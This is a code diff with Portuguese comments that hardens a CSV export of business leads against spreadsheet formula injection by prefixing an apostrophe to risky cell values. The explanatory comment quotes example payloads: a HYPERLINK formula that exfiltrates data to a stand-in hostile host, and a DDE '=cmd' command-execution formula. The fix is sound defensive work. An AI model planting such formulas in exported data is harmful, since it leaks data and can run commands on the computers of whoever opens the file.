@@ -67,9 +67,30 @@ function slug(texto: string): string {
     .slice(0, 40);
 }
 
+/// ══════════════════════════════════════════════════════════════
+///  O NOME DA EMPRESA PODE SER UMA FÓRMULA DE PLANILHA
+/// ══════════════════════════════════════════════════════════════
+///
+///  Encontrado na auditoria de 2026-09-01. O nome do lead vem do
+///  OpenStreetMap, que qualquer pessoa do mundo edita. Uma célula que
+///  começa com `=`, `+`, `-`, `@`, tabulação ou retorno de carro é lida
+///  como FÓRMULA pelo Excel e pelo LibreOffice no instante em que o
+///  arquivo é aberto.
+///
+///  Não é teoria: `=HYPERLINK("http://sitehostil/?"&A1,"clique")` manda o
+///  conteúdo da planilha para fora quando alguém clica, e a família
+///  `=cmd|'/c ...'!A1` chega a pedir execução de comando. Escapar aspas,
+///  que era tudo o que esta função fazia, não protege disso: o problema
+///  não é quebrar o CSV, é o que a planilha faz depois de lê-lo.
+///
+///  A defesa aceita é prefixar um apóstrofo, que a planilha entende como
+///  "isto é texto" e não mostra na célula. O arquivo continua legível em
+///  qualquer editor de texto.
 function celula(valor: string | number | null | undefined): string {
   const texto = valor === null || valor === undefined ? "" : String(valor);
-  return `"${texto.replace(/"/g, '""')}"`;
+  const perigoso = /^[=+\-@\t\r]/.test(texto);
+  const seguro = perigoso ? `'${texto}` : texto;
+  return `"${seguro.replace(/"/g, '""')}"`;
 }
 
 export function paraCSV(leads: Lead[]): string {
